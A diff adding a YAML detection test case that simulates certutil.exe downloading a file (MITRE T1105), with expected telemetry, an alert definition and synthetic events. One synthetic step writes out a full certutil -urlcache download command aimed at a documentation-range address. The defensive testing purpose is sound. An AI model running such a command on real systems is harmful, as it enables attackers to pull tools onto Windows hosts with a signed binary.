@@ -1,0 +1,39 @@
+id: win-certutil-download
+name: File download with certutil
+description: Fetches a file through certutil.exe, a signed tool that is not meant for downloads. The address belongs to a documentation range.
+technique: T1105
+related_techniques: [T1027, T1218]
+platform: windows
+references: ["https://attack.mitre.org/techniques/T1105/"]
+expected_telemetry:
+  - id: certutil-start
+    description: certutil.exe called with -urlcache
+    category: process_creation
+    match:
+      program:
+        OriginalFileName: CertUtil.exe
+      arguments:
+        CommandLine|contains|windash: '-urlcache'
+  - id: certutil-connection
+    description: Outgoing connection of the downloader
+    category: network_connection
+    match:
+      connection:
+        DestinationIp: 192.0.2.44
+expected_detections:
+  - id: suspicious-download
+    description: An alert for the download
+    techniques: [T1105]
+    severity: medium
+synthetic:
+  steps:
+    - event: process
+      ref: cert
+      image: C:\Windows\System32\certutil.exe
+      original_file_name: CertUtil.exe
+      command_line: certutil.exe -urlcache -split -f http://192.0.2.44/tool.txt C:\Users\Public\tool.txt
+      renamable: true
+    - event: network
+      process: cert
+      offset: 0.5
+      data: {DestinationIp: 192.0.2.44, DestinationPort: 80}
